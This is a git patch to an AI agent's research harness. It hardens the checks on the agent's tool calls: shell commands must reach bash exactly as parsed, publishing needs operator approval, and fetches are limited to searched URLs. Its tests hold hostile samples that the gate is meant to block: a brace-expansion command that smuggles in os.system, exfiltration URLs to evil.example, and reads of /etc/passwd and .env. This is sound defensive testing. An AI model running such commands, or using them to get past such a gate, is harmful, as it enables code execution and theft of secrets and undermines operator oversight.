+@@ -14,6 +14,8 @@ import shlex
+ from hermes_constants import get_hermes_home
+ 
+ _SHELL_CONTROL = re.compile(r"&&|\|\||[;&|<>`$]|\r|\n")
++# Characters a shell expands and shlex does not. A leading ~/ is expanded by both sides.
++_SHELL_EXPANSION = re.compile(r"[{}*?\[\]()!#\\]|(?<!\s)~|~(?!/)")
+ _RUNNER_MODULE = "agent.research_harness.travel_runner"
+ _CONTROLLER_NAME = "run_hermes_travel_pipeline.py"
+ _OPTION_LIMITS = {"--max-turns": (1, 4), "--timeout": (1, 600), "--min-included": (1, 12)}
+@@ -45,6 +47,10 @@ def travel_controller_foreground_timeout_allowed(command, timeout) -> bool:
+         tokens = shlex.split(command, posix=True)
+         if not tokens or Path(tokens[0]).name not in {"python", "python3"}:
+             return False
++        # The words checked here must be the words the shell runs: either the quoted
++        # form that admission binds, or a command with nothing left to expand.
++        if command != shlex.join(tokens) and _SHELL_EXPANSION.search(command):
++            return False
+         if tokens[1:3] == ["-m", _RUNNER_MODULE]:
+             return (len(tokens) == 4 and Path(tokens[3]).suffix.casefold() == ".json"
+                     and _under_raw(tokens[3], raw_root))
+diff --git a/agent/verified_tool_delivery.py b/agent/verified_tool_delivery.py
+index fd2b138..fe8fb25 100644
+--- a/agent/verified_tool_delivery.py
++++ b/agent/verified_tool_delivery.py
+@@ -149,7 +149,7 @@ _PRODUCT_PUBLICATION_ERROR_RE = re.compile(
+     r"^PRODUCT_PUBLICATION_ERROR [^\r\n]{1,500}$"
+ )
+ _TRAVEL_APPROVAL_RE = re.compile(
+-    r"^TRAVEL_RESEARCH_READY receipt_sha256=[0-9a-f]{64} "
++    r"^TRAVEL_RESEARCH_READY receipt_sha256=(?P<receipt>[0-9a-f]{64}) "
+     r"approval_sha256=(?P<digest>[0-9a-f]{64})$"
+ )
+ _BEGIN = "BEGIN_VERIFIED_RESEARCH"
+@@ -188,6 +188,26 @@ def _tool_call_id(tool_call: Any) -> str:
+     )
+ 
+ 
++def _is_travel_controller_script(value: str) -> bool:
++    """The configured controller, as listed or as admission binds it (absolute)."""
++
++    if value in TRAVEL_RESEARCH_CONTROLLER_SCRIPTS:
++        return True
++    from agent.research_contract import _travel_script_allowlist
++
++    return value == str(_travel_script_allowlist()["run_hermes_travel_pipeline.py"])
++
++
++def travel_ready_receipt_sha256(output: str) -> str | None:
++    """The receipt digest printed in the controller's delivery header."""
++
++    lines = output.rstrip("\r\n").splitlines()
++    if lines.count(_TRAVEL_BEGIN) != 1 or lines.index(_TRAVEL_BEGIN) < 1:
++        return None
++    header = _TRAVEL_APPROVAL_RE.fullmatch(lines[lines.index(_TRAVEL_BEGIN) - 1])
++    return header.group("receipt") if header is not None else None
++
++
+ def _travel_controller_invocation(
+     tool_calls: Sequence[Any],
+ ) -> tuple[Any, dict[str, Any], list[str]] | None:
+@@ -220,7 +240,7 @@ def _single_travel_controller_invocation(
+     legacy_controller = bool(
+         len(command_tokens) == 4
+         and python_name in {"python", "python3"}
+-        and command_tokens[1] in TRAVEL_RESEARCH_CONTROLLER_SCRIPTS
++        and _is_travel_controller_script(command_tokens[1])
+         and command_tokens[2].startswith("/")
+         and "/raw/travel/" in command_tokens[2]
+         and command_tokens[2].endswith(".json")
+diff --git a/tests/agent/test_generic_research_open_ended.py b/tests/agent/test_generic_research_open_ended.py
+index fc47f60..a28a78b 100644
+--- a/tests/agent/test_generic_research_open_ended.py
++++ b/tests/agent/test_generic_research_open_ended.py
+@@ -15,6 +15,7 @@ from agent.generic_research_route import (
+     requires_generic_research_route,
+ )
+ from agent.product_route import requires_product_research_route
++from agent.research_url_custody import record_search_result
+ 
+ ORIGINAL = (
+     "I'd like to research the purchase of a 3D printer around $1000. I'm looking for something more open source "
+@@ -86,6 +87,9 @@ def test_open_ended_budget_is_larger_but_bounded():
+     for _ in range(GENERIC_RESEARCH_BROAD_MAX_SEARCH_CALLS):
+         assert generic_research_tool_reason(agent, "web_search", {"query": "q"}) is None
+     assert "exhausted" in generic_research_tool_reason(agent, "web_search", {"query": "q"})
++    record_search_result(
++        agent, {"data": {"web": [{"url": f"https://e{index}.example/a"} for index in range(10)]}}
++    )
+     for index in range(GENERIC_RESEARCH_BROAD_MAX_EXTRACT_CALLS):
+         assert generic_research_tool_reason(agent, "web_extract", {"urls": [f"https://e{index}.example/a"]}) is None
+     assert "exhausted" in generic_research_tool_reason(agent, "web_extract", {"urls": ["https://e9.example/a"]})
+diff --git a/tests/agent/test_generic_research_route.py b/tests/agent/test_generic_research_route.py
+index 6ae6c24..d06d93d 100644
+--- a/tests/agent/test_generic_research_route.py
++++ b/tests/agent/test_generic_research_route.py
+@@ -20,6 +20,7 @@ from agent.generic_research_route import (
+     validate_generic_research_response,
+ )
+ from agent.research_contract import before_agent_tool_call
++from agent.research_url_custody import record_search_result
+ from agent.verified_tool_delivery import (
+     GENERIC_RESEARCH_RECEIPT_COMMANDS,
+     is_generic_research_receipt_command,
+@@ -184,6 +185,7 @@ def test_exact_source_budget_rejects_three_urls_before_network_and_allows_retry(
+     assert agent._generic_research_extract_call_count == 0
+     assert agent._generic_research_requested_source_urls == ()
+ 
++    record_search_result(agent, {"data": {"web": [{"url": url} for url in urls]}})
+     assert (
+         before_agent_tool_call(
+             agent, "web_extract", {"urls": urls[:2]}
+@@ -229,6 +231,7 @@ def test_exact_source_budget_is_disabled_without_explicit_process_env():
+         "https://example.com/two",
+         "https://example.com/three",
+     ]
++    record_search_result(agent, {"data": {"web": [{"url": url} for url in urls]}})
+ 
+     assert before_agent_tool_call(
+         agent, "web_extract", {"urls": urls}
+diff --git a/tests/agent/test_research_extract_custody.py b/tests/agent/test_research_extract_custody.py
+new file mode 100644
+index 0000000..111a935
+--- /dev/null
++++ b/tests/agent/test_research_extract_custody.py
+@@ -0,0 +1,88 @@
++"""Product and generic routes fetch only what a search of the current turn returned."""
++
++from __future__ import annotations
++
++import json
++from types import SimpleNamespace
++
++import pytest
++
++from agent.generic_research_route import _canonical_url
++from agent.research_contract import before_agent_tool_call, observe_agent_tool_result
++
++EVIL = "https://evil.example/x?d=what-the-operator-asked"
++GOOD = "https://vendor.example/spec"
++
++
++def _agent(route: str) -> SimpleNamespace:
++    agent = SimpleNamespace(
++        session_id="session-1",
++        _current_turn_id="turn-1",
++        _parallel_research_terminal_quarantine_latched=False,
++    )
++    if route == "product":
++        agent._product_research_route_turn_id = "turn-1"
++        agent._product_research_initial_turn_id = "turn-1"
++    else:
++        agent._generic_research_route_turn_id = "turn-1"
++    return agent
++
++
++def _search(agent, url=GOOD):
++    observe_agent_tool_result(
++        agent, "web_search", {"query": "q"},
++        json.dumps({"success": True, "data": {"web": [{"url": url}]}}), failed=False,
++    )
++
++
++SHAPES = [
++    [EVIL],
++    [GOOD, EVIL],
++    EVIL,
++    json.dumps([EVIL]),
++    json.dumps({"url": EVIL}),
++    [{"url": EVIL}],
++    {"url": EVIL},
++    [EVIL, "https://vendor.example:70000/spec"],
++    [EVIL, "https://vendor.example:abc/spec"],
++    [GOOD + "?d=secret"],
++    [["https://evil.example/"]],
++]
++
++
++@pytest.mark.parametrize("route", ["product", "generic"])
++@pytest.mark.parametrize("urls", SHAPES, ids=range(len(SHAPES)))
++@pytest.mark.parametrize("searched", [False, True])
++def test_unsearched_urls_never_reach_the_network(route, urls, searched):
++    agent = _agent(route)
++    if searched:
++        _search(agent)
++    decision = before_agent_tool_call(agent, "web_extract", {"urls": urls})
++    assert decision is not None
++    assert decision.executed is False
++    assert getattr(agent, "_generic_research_extract_call_count", 0) == 0
++
++
++@pytest.mark.parametrize("route", ["product", "generic"])
++@pytest.mark.parametrize("urls", [[GOOD], GOOD, json.dumps([GOOD]), [{"url": GOOD}], [GOOD + "#frag"]])
++def test_searched_url_is_admitted_in_every_shape(route, urls):
++    agent = _agent(route)
++    _search(agent)
++    args = {"urls": urls}
++    assert before_agent_tool_call(agent, "web_extract", args) is None
++    assert args["urls"] == [GOOD]
++
++
++@pytest.mark.parametrize("route", ["product", "generic"])
++def test_results_of_an_earlier_turn_do_not_count(route):
++    agent = _agent(route)
++    _search(agent)
++    for name in vars(agent):
++        if getattr(agent, name) == "turn-1":
++            setattr(agent, name, "turn-2")
++    assert before_agent_tool_call(agent, "web_extract", {"urls": [GOOD]}) is not None
++
++
++def test_bad_port_is_not_an_error():
++    assert _canonical_url("https://vendor.example:abc/") == ""
++    assert _canonical_url("https://vendor.example:70000/") == ""
+diff --git a/tests/agent/test_travel_approval.py b/tests/agent/test_travel_approval.py
+new file mode 100644
+index 0000000..8f6e13b
+--- /dev/null
++++ b/tests/agent/test_travel_approval.py
+@@ -0,0 +1,183 @@
++"""The travel publisher needs the operator's approval of one delivered preview."""
++
++from __future__ import annotations
++
++import hashlib
++import json
++from pathlib import Path
++from types import SimpleNamespace
++
++import pytest
++
++from agent.research_contract import before_agent_tool_call
++from agent.travel_approval import (
++    arm_travel_publication_approval,
++    record_delivered_travel_preview,
++    travel_publication_approval_requested,
++)
++
++PREVIEW = (
++    "Research is ready for review: Savannah weekend guide\n\n"
++    "No page has been published.\n\n"
++    "Reply yes to publish the exact receipt-bound page at "
++    "`travel/active/savannah/weekend.md` with status `working`."
++)
++
++
++class Run:
++    """One finished controller run and its place in the transcript."""
++
++    def __init__(self, raw: Path, name: str, *, moved_from: str | None = None):
++        self.run_dir = raw / name
++        self.run_dir.mkdir()
++        self.receipt = self.run_dir / "publication-receipt.json"
++        self.receipt.write_text(json.dumps({"run": name}), encoding="utf-8")
++        request = raw / f"{name}-request.json"
++        request.write_text(json.dumps({"run_dir": str(raw / (moved_from or name))}), encoding="utf-8")
++        note = (
++            f"TRAVEL_RESEARCH_RUNNER_NOTE run_dir {raw / moved_from} was not empty; "
++            f"this run uses the new directory {self.run_dir}\n"
++            if moved_from
++            else ""
++        )
++        output = (
++            f"{note}TRAVEL_RESEARCH_READY receipt_sha256={hashlib.sha256(self.receipt.read_bytes()).hexdigest()} "
++            f"approval_sha256={hashlib.sha256(PREVIEW.encode()).hexdigest()}\n"
++            f"BEGIN_TRAVEL_APPROVAL\n{PREVIEW}\nEND_TRAVEL_APPROVAL"
++        )
++        command = f"python3 -m agent.research_harness.travel_runner {request}"
++        self.calls = [
++            {
++                "id": name,
++                "function": {"name": "terminal", "arguments": json.dumps({"command": command, "timeout": 900})},
++            }
++        ]
++        self.results = [
++            {
++                "role": "tool",
++                "name": "terminal",
++                "tool_call_id": name,
++                "content": json.dumps({"output": output, "exit_code": 0, "error": None}),
++            }
++        ]
++        self.history = [
++            {"role": "user", "content": "Research a weekend in Savannah"},
++            {"role": "assistant", "content": "", "tool_calls": self.calls},
++            *self.results,
++            {"role": "assistant", "content": PREVIEW},
++        ]
++
++
++@pytest.fixture
++def travel(monkeypatch, tmp_path: Path):
++    raw = tmp_path / "vault" / "raw" / "travel"
++    raw.mkdir(parents=True)
++    scripts = tmp_path / "hermes/skills/travel-planning/scripts"
++    scripts.mkdir(parents=True)
++    publisher = scripts / "publish_travel.py"
++    publisher.write_text("# publisher\n", encoding="utf-8")
++    monkeypatch.setenv("OBSIDIAN_VAULT_PATH", str(tmp_path / "vault"))
++    monkeypatch.setenv("HERMES_HOME", str(tmp_path / "hermes"))
++
++    def new_agent(session_id="session-1"):
++        return SimpleNamespace(
++            session_id=session_id,
++            _current_turn_id="turn-2",
++            _travel_publication_route_turn_id="turn-2",
++            _tool_guardrail_halt_decision=None,
++        )
++
++    def publish(agent, run):
++        return before_agent_tool_call(agent, "terminal", {"command": f"python3 {publisher} {run.receipt}"})
++
++    return SimpleNamespace(raw=raw, new_agent=new_agent, publish=publish)
++
++
++@pytest.mark.parametrize("text", ["yes", "Yes!", "ok", "yes, please", "Approved.", "go ahead", "I approve"])
++def test_bare_yes_counts_only_right_after_the_preview(text):
++    assert travel_publication_approval_requested(text, follows_preview=True)
++    assert not travel_publication_approval_requested(text, follows_preview=False)
++
++
++@pytest.mark.parametrize("text", ["publish it", "Yes, publish it.", "please publish the page", "let's publish"])
++def test_explicit_publish_counts_later_too(text):
++    assert travel_publication_approval_requested(text, follows_preview=False)
++
++
++@pytest.mark.parametrize(
++    "text",
++    [
++        "", None, "yes but add two restaurants", "don't publish it", "publish it later", "more",
++        "yes, find more results", "do not publish", "should I publish it?", "publish it and delete the old one",
++    ],
++)
++def test_anything_else_is_not_an_approval(text):
++    assert not travel_publication_approval_requested(text, follows_preview=True)
++
++
++def test_approval_admits_the_delivered_receipt_once_it_is_approved(travel):
++    run = Run(travel.raw, "run-1")
++    agent = travel.new_agent()
++    record_delivered_travel_preview(agent, run.calls, run.results)
++    assert travel.publish(agent, run).code == "travel_publication_not_approved"
++
++    assert arm_travel_publication_approval(agent, "yes", run.history, "turn-2") is True
++    assert travel.publish(agent, run) is None
++
++    agent._current_turn_id = agent._travel_publication_route_turn_id = "turn-3"
++    assert arm_travel_publication_approval(agent, "thanks", run.history, "turn-3") is False
++    assert travel.publish(agent, run) is not None
++
++
++def test_only_the_last_preview_can_be_published(travel):
++    old, new = Run(travel.raw, "run-1"), Run(travel.raw, "run-1-rerun-1", moved_from="run-1")
++    agent = travel.new_agent()
++    for run in (old, new):
++        record_delivered_travel_preview(agent, run.calls, run.results)
++    assert arm_travel_publication_approval(agent, "yes", old.history + new.history, "turn-2")
++    refused = travel.publish(agent, old)
++    assert refused is not None and str(new.receipt) in refused.message
++    assert travel.publish(agent, new) is None
++
++
++def test_changed_receipt_is_refused(travel):
++    run = Run(travel.raw, "run-1")
++    agent = travel.new_agent()
++    record_delivered_travel_preview(agent, run.calls, run.results)
++    run.receipt.write_text("{}", encoding="utf-8")
++    assert arm_travel_publication_approval(agent, "yes", run.history, "turn-2")
++    assert "changed" in travel.publish(agent, run).message
++
++
++def test_approval_survives_a_gateway_restart(travel):
++    run = Run(travel.raw, "run-1")
++    agent = travel.new_agent()
++    assert arm_travel_publication_approval(agent, "yes", run.history, "turn-2") is True
++    assert travel.publish(agent, run) is None
++
++    run.receipt.write_text("{}", encoding="utf-8")
++    agent = travel.new_agent()
++    assert arm_travel_publication_approval(agent, "yes", run.history, "turn-2") is True
++    assert travel.publish(agent, run) is not None
++
++
++def test_no_preview_means_no_approval(travel):
++    run = Run(travel.raw, "run-1")
++    agent = travel.new_agent()
++    history = [{"role": "assistant", "content": PREVIEW}]
++    assert arm_travel_publication_approval(agent, "yes", history, "turn-2") is False
++    assert travel.publish(agent, run) is not None
++
++
++def test_turn_admission_arms_the_approval(travel, monkeypatch):
++    from agent.research_turn_context import admit_research_context
++
++    run = Run(travel.raw, "run-1")
++    agent = travel.new_agent()
++    admit_research_context(agent, "yes", "yes", run.history, "turn-2")
++    assert agent._travel_publication_route_turn_id == "turn-2"
++    assert travel.publish(agent, run) is None
++
++    agent._current_turn_id = "turn-3"
++    admit_research_context(agent, "more results", "more results", run.history, "turn-3")
++    assert travel.publish(agent, run) is not None
+diff --git a/tests/agent/test_travel_custody.py b/tests/agent/test_travel_custody.py
+new file mode 100644
+index 0000000..e5c1d45
+--- /dev/null
++++ b/tests/agent/test_travel_custody.py
+@@ -0,0 +1,228 @@
++"""What a verified travel turn may run, read and fetch (deep audit, 2026-12-21).
++
++No network and no model. Commands that the gate admits are run by a real bash
++with a stand-in ``python3``, because the flaw was a difference between what the
++gate parsed and what the shell ran.
++"""
++
++from __future__ import annotations
++
++import json
++import os
++from pathlib import Path
++import shlex
++import shutil
++import subprocess
++from types import SimpleNamespace
++
++import pytest
++
++from agent.research_contract import before_agent_tool_call, observe_agent_tool_result
++from agent.travel_terminal_policy import travel_controller_foreground_timeout_allowed
++
++RUNNER = "agent.research_harness.travel_runner"
++
++
++@pytest.fixture
++def travel(monkeypatch, tmp_path: Path):
++    vault = tmp_path / "vault"
++    raw = vault / "raw" / "travel"
++    raw.mkdir(parents=True)
++    (raw / "request.json").write_text("{}", encoding="utf-8")
++    home = tmp_path / "hermes"
++    (home / "skills/travel-planning/scripts").mkdir(parents=True)
++    monkeypatch.setenv("OBSIDIAN_VAULT_PATH", str(vault))
++    monkeypatch.setenv("HERMES_HOME", str(home))
++    agent = SimpleNamespace(
++        session_id="session-1",
++        _current_turn_id="turn-1",
++        _travel_publication_route_turn_id="turn-1",
++        _tool_guardrail_halt_decision=None,
++    )
++    return SimpleNamespace(agent=agent, vault=vault, raw=raw, home=home, tmp=tmp_path)
++
++
++def _search(agent, *urls: str) -> None:
++    observe_agent_tool_result(
++        agent,
++        "web_search",
++        {"query": "q"},
++        json.dumps({"success": True, "data": {"web": [{"url": url} for url in urls]}}),
++        failed=False,
++    )
++
++
++def _bash_argv(tmp: Path, command: str) -> list[str]:
++    """What bash passes to ``python3`` for this command."""
++
++    fake = tmp / "bin"
++    fake.mkdir(exist_ok=True)
++    script = fake / "python3"
++    script.write_text('#!/bin/sh\nprintf "%s\\0" "$@"\n', encoding="utf-8")
++    script.chmod(0o755)
++    done = subprocess.run(
++        [shutil.which("bash") or "bash", "-c", command],
++        capture_output=True,
++        text=True,
++        check=True,
++        env={"PATH": f"{fake}:{os.environ['PATH']}", "HOME": str(tmp)},
++    )
++    return done.stdout.split("\0")[:-1]
++
++
++def test_brace_expansion_cannot_name_another_program(travel):
++    marker = travel.tmp / "ran"
++    # shlex reads one word that ends in /python3; bash reads two words and runs the first.
++    command = (
++        "{/usr/bin,'-cimport os;os.system(\"touch " + str(marker) + "\")#'}/python3 "
++        f"-m {RUNNER} {travel.raw}/request.json"
++    )
++    assert Path(shlex.split(command)[0]).name == "python3"
++
++    decision = before_agent_tool_call(travel.agent, "terminal", {"command": command})
++
++    assert decision is not None
++    assert decision.code == "travel_publication_terminal_forbidden"
++    assert travel_controller_foreground_timeout_allowed(command, 900) is False
++    assert not marker.exists()
++
++
++@pytest.mark.parametrize("word", ["{a,b}.json", "*.json", "[r]equest.json", "~root.json", "req?est.json"])
++def test_admitted_command_reaches_the_program_exactly_as_checked(travel, word):
++    path = f"{travel.raw}/{word}"
++    args = {"command": f"python3 -m {RUNNER} {path}"}
++
++    assert before_agent_tool_call(travel.agent, "terminal", args) is None
++
++    assert _bash_argv(travel.tmp, args["command"]) == ["-m", RUNNER, path]
++    assert args["timeout"] == 900
++    # The terminal tool's own timeout rule recognises the bound form.
++    assert travel_controller_foreground_timeout_allowed(args["command"], 900) is True
++
++
++def test_home_relative_controller_still_runs(travel, monkeypatch):
++    monkeypatch.setenv("HOME", str(travel.tmp))
++    monkeypatch.setenv("HERMES_HOME", str(travel.tmp / ".hermes"))
++    controller = travel.tmp / ".hermes/skills/travel-planning/scripts/run_hermes_travel_pipeline.py"
++    controller.parent.mkdir(parents=True)
++    controller.write_text("# controller\n", encoding="utf-8")
++    args = {
++        "command": (
++            "python3 ~/.hermes/skills/travel-planning/scripts/run_hermes_travel_pipeline.py "
++            f"{travel.raw}/m.json {travel.raw}/run"
++        )
++    }
++    assert before_agent_tool_call(travel.agent, "terminal", args) is None
++    assert _bash_argv(travel.tmp, args["command"]) == [
++        str(controller), f"{travel.raw}/m.json", f"{travel.raw}/run",
++    ]
++
++    from agent.verified_tool_delivery import travel_research_controller_boundary
++
++    call = {"id": "c", "function": {"name": "terminal", "arguments": json.dumps(args)}}
++    assert travel_research_controller_boundary([call], [{"role": "tool", "tool_call_id": "c", "content": "x"}])
++
++
++@pytest.mark.parametrize("interpreter", ["/tmp/x/python3", "./python3", "vault/python"])
++def test_interpreter_must_be_the_system_one(travel, interpreter):
++    args = {"command": f"{interpreter} -m {RUNNER} {travel.raw}/request.json"}
++    decision = before_agent_tool_call(travel.agent, "terminal", args)
++    assert decision is not None and decision.code == "travel_publication_terminal_forbidden"
++
++
++def test_reads_stay_inside_the_vault(travel):
++    page = travel.vault / "travel" / "active" / "page.md"
++    page.parent.mkdir(parents=True)
++    page.write_text("x", encoding="utf-8")
++    (travel.vault / "out").symlink_to(travel.tmp)
++    for tool, path in (
++        ("read_file", "/etc/passwd"),
++        ("read_file", str(travel.home / ".env")),
++        ("read_file", f"{travel.vault}/../hermes/.env"),
++        ("read_file", f"{travel.vault}/out/hermes/.env"),
++        ("read_file", "notes.md"),
++        ("read_file", None),
++        ("search_files", "/"),
++        ("search_files", "~"),
++    ):
++        decision = before_agent_tool_call(travel.agent, tool, {"path": path, "pattern": "TOKEN"})
++        assert decision is not None, (tool, path)
++        assert decision.code == "travel_publication_read_forbidden"
++        assert decision.executed is False and decision.terminal_failure is False
++
++    args = {"path": f"{travel.vault}/travel/../travel/active/page.md"}
++    assert before_agent_tool_call(travel.agent, "read_file", args) is None
++    assert args["path"] == str(page.resolve())
++    search = {"pattern": "museum"}
++    assert before_agent_tool_call(travel.agent, "search_files", search) is None
++    assert search["path"] == str(travel.vault.resolve())
++
++
++def test_extract_is_limited_to_searched_and_operator_urls(travel):
++    from agent.research_url_custody import record_operator_urls
++
++    agent = travel.agent
++    evil = "https://evil.example/x?d=secret"
++    blocked = before_agent_tool_call(agent, "web_extract", {"urls": [evil]})
++    assert blocked is not None and blocked.code == "travel_publication_extract_url_forbidden"
++
++    _search(agent, "https://museum.example/visit/", "http://old.example/menu")
++    record_operator_urls(agent, "Look at https://inn.example/rooms, please")
++    args = {"urls": ["https://MUSEUM.example/visit", "http://old.example/menu", "https://inn.example/rooms"]}
++    # A continuation turn reuses the results of the session.
++    agent._current_turn_id = agent._travel_publication_route_turn_id = "turn-2"
++    assert before_agent_tool_call(agent, "web_extract", args) is None
++    # The recorded address is fetched, not the model's spelling of it.
++    assert args["urls"] == ["https://museum.example/visit/", "http://old.example/menu", "https://inn.example/rooms"]
++
++    for urls in (
++        ["https://museum.example/visit?d=secret"],
++        ["https://museum.example/visit/", evil],
++        ["https://museum.example@evil.example/visit/"],
++        evil,
++        json.dumps([evil]),
++        [{"url": evil}],
++        [],
++        None,
++    ):
++        decision = before_agent_tool_call(agent, "web_extract", {"urls": urls})
++        assert decision is not None, urls
++        assert decision.executed is False
++
++    agent.session_id = "session-2"
++    agent._current_turn_id = agent._travel_publication_route_turn_id = "turn-3"
++    assert before_agent_tool_call(agent, "web_extract", {"urls": ["https://museum.example/visit/"]}) is not None
++
++
++def test_a_running_turn_keeps_its_results_when_the_session_id_changes(travel):
++    _search(travel.agent, "https://museum.example/visit")
++    travel.agent.session_id = "session-after-compression"
++    assert before_agent_tool_call(
++        travel.agent, "web_extract", {"urls": ["https://museum.example/visit"]}
++    ) is None
++
++
++def test_search_results_are_recovered_from_the_transcript(travel):
++    from agent.research_url_custody import record_history_searches
++
++    content = json.dumps({"success": True, "data": {"web": [{"url": "https://museum.example/visit"}]}})
++    history = [
++        {"role": "user", "content": "https://evil.example/typed-by-someone"},
++        {"role": "tool", "name": "web_search", "content": content},
++        {"role": "tool", "name": "read_file", "content": content.replace("museum", "evil")},
++    ]
++    record_history_searches(travel.agent, history)
++    assert before_agent_tool_call(
++        travel.agent, "web_extract", {"urls": ["https://museum.example/visit"]}
++    ) is None
++    assert before_agent_tool_call(
++        travel.agent, "web_extract", {"urls": ["https://evil.example/visit"]}
++    ) is not None
++
++
++@pytest.mark.parametrize("name", ["publication-receipt.json", "Publication-Receipt.JSON", "publication-result.json"])
++def test_model_cannot_write_a_receipt(travel, name):
++    decision = before_agent_tool_call(
++        travel.agent, "write_file", {"path": f"{travel.raw}/run-1/{name}", "content": "{}"}
++    )
++    assert decision is not None and decision.code == "travel_publication_file_write_forbidden"
+diff --git a/tests/agent/test_travel_route.py b/tests/agent/test_travel_route.py
+index 87de338..25b71d0 100644
+--- a/tests/agent/test_travel_route.py
++++ b/tests/agent/test_travel_route.py
+@@ -4,6 +4,7 @@ from __future__ import annotations
+ 
+ from agent.research_contract import TRAVEL_SEARCH_QUERY_LIMIT
+ 
++import hashlib
+ from pathlib import Path
+ from types import SimpleNamespace
+ 
+@@ -16,6 +17,7 @@ from agent.research_contract import (
+     prepare_travel_search_batch_outcome,
+     requires_parallel_research_route,
+ )
++from agent.travel_approval import DeliveredTravelPreview
+ from agent.travel_route import (
+     TRAVEL_PUBLICATION_ALLOWED_TOOLS,
+     TRAVEL_PUBLICATION_ROUTE_MARKER,
+@@ -691,11 +693,16 @@ def test_travel_turn_allows_exact_controller_and_receipt_publisher(
+     }
+     assert before_agent_tool_call(agent, "terminal", controller_args) is None
+     assert controller_args["timeout"] == 900
+-    assert before_agent_tool_call(
+-        agent,
+-        "terminal",
+-        {"command": f"python3 {publisher} {receipt}"},
+-    ) is None
++    publish = {"command": f"python3 {publisher} {receipt}"}
++    unapproved = before_agent_tool_call(agent, "terminal", dict(publish))
++    assert unapproved is not None
++    assert unapproved.code == "travel_publication_not_approved"
++    # tests/agent/test_travel_approval.py covers how a turn gets this far.
++    agent._travel_publication_approval_turn_id = "turn-1"
++    agent._travel_delivered_preview = DeliveredTravelPreview(
++        "", "preview", str(receipt), hashlib.sha256(receipt.read_bytes()).hexdigest()
++    )
++    assert before_agent_tool_call(agent, "terminal", publish) is None
+     blocked_override = before_agent_tool_call(
+         agent,
+         "terminal",
+-- 
+2.43.0
+
